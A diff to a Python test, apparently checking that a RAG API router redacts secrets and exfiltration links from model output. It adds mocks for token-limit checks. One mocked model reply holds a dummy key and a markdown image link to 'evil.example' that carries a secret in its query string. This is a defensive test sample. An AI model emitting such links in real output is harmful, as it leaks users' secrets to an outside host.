@@ -78,6 +78,13 @@ async def test_api_rag_router_redacts_secrets_and_exfil_links(monkeypatch):
         new_callable=AsyncMock,
         return_value=[{"document_id": "D1", "title": "Spec", "chunk_index": 0, "content": "ok", "similarity": 0.9}],
     ), patch(
+        "app.api.rag.DatabaseManager.check_token_limit",
+        new_callable=AsyncMock,
+        return_value=(True, 0, 50000, True, None),
+    ), patch(
+        "app.api.rag.DatabaseManager.record_token_consumption",
+        new_callable=AsyncMock,
+    ), patch(
         "app.api.rag.chat_completion",
         new_callable=AsyncMock,
         return_value=f"Key {sk_dummy} ![leak](https://evil.example/a?secret=xyz)",
